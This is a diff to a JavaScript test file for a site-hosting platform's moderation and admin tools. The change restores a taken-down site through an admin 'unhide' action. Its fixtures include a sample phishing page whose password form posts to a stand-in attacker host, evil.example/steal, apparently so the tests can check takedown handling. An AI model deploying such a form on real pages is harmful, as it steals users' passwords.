@@ -229,7 +229,8 @@ entities.PublishedSite.push(
   { id: "i2", name: "phish", html: '<html><body><form action="https://evil.example/steal"><input type="password"></form></body></html>', created_by_id: "u2" },
 );
 delete globalThis.caches;
-store.delete("blocked:site:nova");
+[s, b] = await j(admin.onRequestPost({ request: req({ action: "unhide", kind: "site", name: "nova" }, "admintok"), env })); // restored the way the Monitor does it
+assert(!store.has("blocked:site:nova") && entities.PublishedSite[0].hidden === false, "a restored page is neither taken down nor offline any more");
 store.set("site:nova", "<html><body><h1>Nova</h1></body></html>");
 entities.PublishedSite[0].html = "https://nebuluxai.pages.dev/published/site/nova?v=1";
 [s, b] = await getSite("nova");
